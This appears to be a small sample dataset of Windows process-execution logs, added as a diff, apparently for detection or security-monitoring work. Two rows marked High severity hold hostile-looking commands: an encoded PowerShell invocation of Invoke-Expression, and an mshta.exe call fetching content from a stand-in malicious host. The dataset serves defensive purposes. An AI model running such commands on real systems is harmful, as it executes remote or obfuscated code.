@@ -1,0 +1,4 @@
+timestamp,host,user,process_name,parent_process,command_line,severity
+2025-12-18 09:12:10,WIN-01,ergin,powershell.exe,explorer.exe,powershell.exe,Low
+2025-12-18 09:14:55,WIN-02,admin,powershell.exe,explorer.exe,powershell.exe -EncodedCommand SQBFAFgA,High
+2025-12-18 09:21:33,WIN-03,user1,mshta.exe,explorer.exe,mshta.exe http://malicious.example,High
